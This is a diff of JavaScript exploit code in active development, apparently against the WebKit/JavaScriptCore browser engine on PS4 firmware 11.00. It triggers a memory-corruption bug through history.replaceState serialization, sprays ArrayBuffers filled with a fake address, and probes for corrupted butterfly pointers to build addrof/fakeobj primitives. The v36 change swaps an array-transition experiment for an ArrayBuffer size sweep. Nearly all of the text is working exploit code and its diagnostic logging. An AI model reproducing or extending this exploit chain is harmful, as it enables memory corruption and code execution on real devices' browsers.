@@ -443,195 +443,185 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- CLEAN TRANSITION + DOUBLE→ARRAYSTORAGE FAKEOBJ (v35) ---
-    // v34: Transition rejected when object at OOB[0x10000].
-    // JSC DOES scan publicLength during Contiguous→Double transition.
+    // --- AB SIZE SWEEP: FIND BUTTERFLY POINTER CORRUPTION (v36) ---
+    // v24-v35: 256KB ABs → SSV only corrupts LENGTH (0x50001), not butterfly ptr.
+    // On PS4 11.00, wobkot uses 4MB ABs → corrupts butterfly POINTER → fakeobj.
+    // Hypothesis: AB size controls which field gets corrupted in deserialization.
+    // Larger ABs shift the BigInt data to overlap with the butterfly pointer slot.
     //
-    // NEW PLAN:
-    // 1. Fire SSV, DON'T put objects in OOB (keep OOB zeroed/empty)
-    // 2. Clear all objects from in-bounds (0-0xFFFF)
-    // 3. Transition to Double → should succeed (OOB is empty holes)
-    // 4. In Double mode, write fake_addr raw bits to OOB
-    // 5. Trigger Double→ArrayStorage transition (string property)
-    //    If JSC only re-encodes elements within vectorLength during this
-    //    transition, OOB data stays as raw IEEE754 bits (= fake_addr)
-    // 6. In ArrayStorage, OOB is read as JSValue → if bits = cell pointer → fakeobj!
+    // Key change: use NUMBERS as spray filler (not {} objects).
+    // This saves ~4MB GC heap, allowing much larger ABs without OOM.
     //
-    // Also: scan ALL in-bounds positions for unexpected values/fake_addr
+    // Test: 1MB ABs with number filler. Check if corruption now affects
+    // the butterfly pointer (c[2] = object at fake_addr) instead of just length.
 
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
     var _convU32 = new Uint32Array(_convBuf);
-    function bitsToDouble(lo, hi) {
-      _convU32[0] = lo; _convU32[1] = hi;
-      return _convF64[0];
-    }
     function doubleBits(d) {
       _convF64[0] = d;
       return { lo: _convU32[0], hi: _convU32[1] };
     }
 
-    // Fire SSV (no pre-alloc targets to save memory)
-    logger.info('Firing SSV...');
-    var corrupted = null;
-    for (var att = 0; att < 10; att++) {
-      try {
-        var crafted = new Array(0x10000);
-        var sprayLen = crafted.length - 3;
-        var spray = new Array(sprayLen);
-        spray[0] = BigInt(1);
-        spray[1] = new ArrayBuffer(0x40000);
-        spray[2] = new ArrayBuffer(0x40000);
-        for (var si = 3; si < sprayLen; si++) spray[si] = {};
-        crafted[0] = spray;
-        crafted[1] = {};
-        crafted[2] = crafted;
-        crafted[crafted.length - 6] = -64000;
-        var ab1 = new Uint32Array(spray[1]);
-        var ab2 = new Uint32Array(spray[2]);
-        for (var j = 0; j < ab1.length; j += 2) {
-          ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
-        }
-        ab2.set(ab1);
-        history.replaceState(crafted, '');
-        crafted = null; spray = null; ab1 = null; ab2 = null;
-        var c = history.state;
-        history.replaceState(null, '');
-        if (c.length === 0x10000) continue;
-        corrupted = c;
-        logger.info('FIRED (att ' + (att+1) + ') len=0x' + corrupted.length.toString(16));
-        break;
-      } catch(e) { continue; }
-      await new Promise(function(r) { setTimeout(r, 200); });
-    }
-    if (!corrupted) throw new Error('SSV failed 10 attempts');
+    var AB_SIZES = [0x100000]; // 1MB — save memory with number filler
+    var results = [];
 
-    // 1. Quick scan: any in-bounds position with unexpected type?
-    logger.info('Scanning in-bounds for anomalies...');
-    var anomalies = 0;
-    for (var si2 = 3; si2 < 0x10000; si2++) {
-      var sv = corrupted[si2];
-      if (sv !== undefined) {
-        anomalies++;
-        if (anomalies <= 3) {
-          logger.debug('anomaly idx=' + si2 + ' type=' + typeof sv +
-            (typeof sv === 'number' ? ' val=' + sv : ''));
-        }
-      }
-    }
-    logger.info('In-bounds anomalies (3..0xFFFF non-undef): ' + anomalies);
+    for (var szi = 0; szi < AB_SIZES.length; szi++) {
+      var abSize = AB_SIZES[szi];
+      var abLabel = (abSize / 1024) + 'KB';
+      logger.info('=== SSV with AB=' + abLabel + ', number filler ===');
 
-    // 2. CLEAN transition: NO objects in OOB
-    logger.info('=== Clean Contiguous→Double transition ===');
-
-    // Save spray ref for later
-    var savedSpray = corrupted[0];
-
-    // Clear ALL object values from in-bounds
-    for (var ci = 0; ci < 0x10000; ci++) {
-      var cv = corrupted[ci];
-      if (cv !== undefined && typeof cv !== 'number') {
-        corrupted[ci] = ci; // replace with index number
-      }
-    }
-    // Also set control value to a number
-    corrupted[0] = 1.1;
-    logger.info('Cleared objects, set [0]=1.1');
-
-    // Check a value to see if mode changed
-    var preCheck = corrupted[1];
-    logger.info('Pre-check: [1] type=' + typeof preCheck + ' val=' + preCheck);
-
-    // Write 1.1 again to ensure transition attempt
-    corrupted[1] = 2.2;
-    corrupted[2] = 3.3;
-
-    // Now check if we're in Double mode
-    // In Contiguous: writing int 42 → reading back gives 42 (number)
-    // In Double: writing int 42 → reading back gives 42.0 (also number)
-    // Distinction: write NaN → Contiguous stores the JSValue for NaN (canonical)
-    //              In Double mode, NaN is stored as raw IEEE754 bits
-    // Better test: read OOB — in Contiguous, zeroed bytes = undefined (empty slot)
-    //              In Double, zeroed bytes = 0.0 (the number 0)
-    var oobTest = corrupted[0x10000];
-    var oobType = typeof oobTest;
-    logger.info('OOB[0x10000] after transition: type=' + oobType +
-      (oobType === 'number' ? ' val=' + oobTest : ''));
-
-    if (oobType === 'number') {
-      logger.info('DOUBLE MODE CONFIRMED! OOB reads as 0.0 (not undefined)');
-
-      // 3. Write fake_addr raw bits to OOB as a double
-      var fakeDouble = bitsToDouble(fake_addr.lo, fake_addr.hi);
-      corrupted[0x10001] = fakeDouble;
-      logger.info('Wrote fake_addr bits to [0x10001]');
-
-      // Verify: read back in Double mode
-      var rb = corrupted[0x10001];
-      var rbBits = doubleBits(rb);
-      logger.info('Double readback: lo=0x' + rbBits.lo.toString(16) +
-        ' hi=0x' + rbBits.hi.toString(16) +
-        (rbBits.lo === fake_addr.lo && rbBits.hi === fake_addr.hi ? ' MATCH' : ' MISMATCH'));
-
-      // 4. Trigger Double → ArrayStorage transition
-      // Setting a non-numeric property on the array triggers this
-      logger.info('Triggering Double→ArrayStorage...');
-      corrupted.x = 'trigger';
-
-      // 5. Check OOB in ArrayStorage mode
-      var asOob = corrupted[0x10001];
-      var asType = typeof asOob;
-      logger.info('ArrayStorage OOB[0x10001]: type=' + asType);
-
-      if (asType === 'object' && asOob !== null) {
-        logger.info('FAKEOBJ SUCCESS!!! Got object from raw bits!');
+      var corrupted = null;
+      for (var att = 0; att < 5; att++) {
         try {
-          var fa = addrof(asOob);
-          logger.info('fakeobj addr: ' + fa[0].toString(16));
-          logger.info('expected:     ' + fake_addr.toString(16));
+          var crafted = new Array(0x10000);
+          var sprayLen = crafted.length - 3;
+          var spray = new Array(sprayLen);
+          spray[0] = BigInt(1);
+          spray[1] = new ArrayBuffer(abSize);
+          spray[2] = new ArrayBuffer(abSize);
+          // NUMBER filler instead of objects — saves ~4MB!
+          for (var si = 3; si < sprayLen; si++) spray[si] = si;
+          crafted[0] = spray;
+          crafted[1] = {};
+          crafted[2] = crafted;
+          crafted[crafted.length - 6] = -64000;
+          // Fill ABs with fake_addr
+          var ab1 = new Uint32Array(spray[1]);
+          var ab2 = new Uint32Array(spray[2]);
+          for (var j = 0; j < ab1.length; j += 2) {
+            ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
+          }
+          ab2.set(ab1);
+          history.replaceState(crafted, '');
+          crafted = null; spray = null; ab1 = null; ab2 = null;
+          var c = history.state;
+          history.replaceState(null, '');
+          if (c.length === 0x10000) { continue; }
+          corrupted = c;
+          logger.info('FIRED att=' + (att+1) + ' len=0x' + corrupted.length.toString(16));
+          break;
         } catch(e) {
-          logger.info('addrof err: ' + e.message);
+          logger.info('att ' + (att+1) + ' error: ' + e.message);
+          continue;
         }
-      } else if (asType === 'number') {
-        var asBits = doubleBits(asOob);
-        logger.info('Still number: lo=0x' + asBits.lo.toString(16) +
-          ' hi=0x' + asBits.hi.toString(16));
-
-        // Check if DoubleEncodeOffset was added
-        // Original bits: fake_addr (lo, hi)
-        // After re-encode: lo unchanged, hi += 0x00020000
-        var expectedHi = (fake_addr.hi + 0x00020000) >>> 0;
-        if (asBits.hi === expectedHi && asBits.lo === fake_addr.lo) {
-          logger.info('DoubleEncodeOffset was ADDED to OOB — transition re-encoded OOB');
-        }
-      } else if (asType === 'undefined') {
-        logger.info('OOB became undefined in ArrayStorage');
       }
 
-      // Also test: what about reading in-bounds?
-      var asInBound = corrupted[0];
-      logger.info('ArrayStorage [0]: type=' + typeof asInBound +
-        ' val=' + asInBound);
-
-    } else if (oobType === 'undefined') {
-      logger.info('Still Contiguous (OOB=undefined). Transition failed or not triggered.');
-
-      // The corrupted array might not transition because it has holes.
-      // Try: fill some OOB with numbers to eliminate holes
-      logger.info('Trying: fill OOB with 0.0 to remove holes...');
-      for (var fi = 0x10000; fi < 0x10010; fi++) {
-        corrupted[fi] = 0.0;
+      if (!corrupted) {
+        logger.info(abLabel + ': no corruption in 5 attempts');
+        results.push(abLabel + ': NO FIRE');
+        continue;
       }
-      var fi2Check = corrupted[0x10000];
-      logger.info('After fill: [0x10000] type=' + typeof fi2Check + ' val=' + fi2Check);
 
-      // Check if writing doubles to OOB changes the mode
-      corrupted[0x10010] = 1.1;
-      var oobD = corrupted[0x10010];
-      logger.info('[0x10010] type=' + typeof oobD + ' val=' + oobD);
+      // Detailed diagnostic: check c[0], c[1], c[2] and more
+      var r = abLabel + ': len=0x' + corrupted.length.toString(16);
+
+      // c[0] — should be spray array if butterfly intact
+      var c0 = corrupted[0];
+      var c0info = 'c0=' + typeof c0;
+      if (typeof c0 === 'object' && c0 !== null) {
+        c0info += ' isArr=' + Array.isArray(c0);
+        try { c0info += ' addr=0x' + addrof(c0)[0].toString(16); } catch(e) {}
+        if (Array.isArray(c0)) c0info += ' len=' + c0.length;
+      } else if (typeof c0 === 'number') {
+        var b = doubleBits(c0);
+        c0info += ' bits=0x' + b.hi.toString(16) + b.lo.toString(16);
+      }
+      logger.info(c0info);
+
+      // c[1] — should be {} if butterfly intact
+      var c1 = corrupted[1];
+      var c1info = 'c1=' + typeof c1;
+      if (typeof c1 === 'object' && c1 !== null) {
+        try { c1info += ' addr=0x' + addrof(c1)[0].toString(16); } catch(e) {}
+      } else if (typeof c1 === 'number') {
+        var b1 = doubleBits(c1);
+        c1info += ' bits=0x' + b1.hi.toString(16) + b1.lo.toString(16);
+      }
+      logger.info(c1info);
+
+      // c[2] — THE KEY: if butterfly was corrupted, this should be fake_addr!
+      var c2 = corrupted[2];
+      var c2info = 'c2=' + typeof c2;
+      if (typeof c2 === 'object' && c2 !== null) {
+        try {
+          var c2a = addrof(c2)[0];
+          c2info += ' addr=0x' + c2a.toString(16);
+          if (c2a.eq(fake_addr)) {
+            c2info += ' *** FAKE_ADDR MATCH! FAKEOBJ! ***';
+          }
+        } catch(e) {}
+        c2info += ' isArr=' + Array.isArray(c2);
+        // Check if c2 IS corrupted (self-ref → same as corrupted)
+        c2info += ' isSelf=' + (c2 === corrupted);
+      } else if (typeof c2 === 'number') {
+        var b2 = doubleBits(c2);
+        c2info += ' bits=0x' + b2.hi.toString(16) + b2.lo.toString(16);
+        // Check if bits match fake_addr
+        if (b2.lo === fake_addr.lo && b2.hi === fake_addr.hi) {
+          c2info += ' *** BITS=FAKE_ADDR! ***';
+        }
+      }
+      logger.info(c2info);
+
+      // Check more indices for fake_addr matches
+      var fakeMatches = 0;
+      for (var ci = 3; ci < Math.min(corrupted.length, 20); ci++) {
+        var cv = corrupted[ci];
+        if (typeof cv === 'object' && cv !== null) {
+          try {
+            var ca = addrof(cv)[0];
+            if (ca.eq(fake_addr)) {
+              logger.info('c[' + ci + '] = object at fake_addr!');
+              fakeMatches++;
+            }
+          } catch(e) {}
+        }
+      }
+
+      // Also scan further: c[100], c[1000], c[0xFFFA]
+      var spotChecks = [100, 1000, 0x2000, 0x8000, 0xFFFA, 0xFFFD];
+      for (var sci = 0; sci < spotChecks.length; sci++) {
+        var si3 = spotChecks[sci];
+        if (si3 >= corrupted.length) continue;
+        var sv3 = corrupted[si3];
+        if (sv3 !== undefined) {
+          var sv3info = 'c[0x' + si3.toString(16) + ']=' + typeof sv3;
+          if (typeof sv3 === 'object' && sv3 !== null) {
+            try {
+              var sa = addrof(sv3)[0];
+              sv3info += ' addr=0x' + sa.toString(16);
+              if (sa.eq(fake_addr)) sv3info += ' FAKE_ADDR!';
+            } catch(e) {}
+          } else if (typeof sv3 === 'number') {
+            sv3info += ' val=' + sv3;
+          }
+          logger.info(sv3info);
+        }
+      }
+
+      // Check OOB region
+      var oobCheck = corrupted[0x10000];
+      logger.info('OOB[0x10000]=' + typeof oobCheck +
+        (typeof oobCheck === 'number' ? ' val=' + oobCheck : ''));
+
+      r += ' c0=' + typeof c0 + ' c2=' + typeof c2 + ' fakeMatch=' + fakeMatches;
+      results.push(r);
+
+      if (fakeMatches > 0) {
+        logger.info('FAKEOBJ FOUND! Proceeding with wobkot wiring...');
+        // The fakeobj is at the index where we found the match
+        // Continue to full exploit chain
+        break;
+      }
     }
 
-    throw new Error('v35 clean transition diagnostic complete');
+    logger.info('=== Results summary ===');
+    for (var ri = 0; ri < results.length; ri++) {
+      logger.info(results[ri]);
+    }
+
+    throw new Error('v36 AB size sweep complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
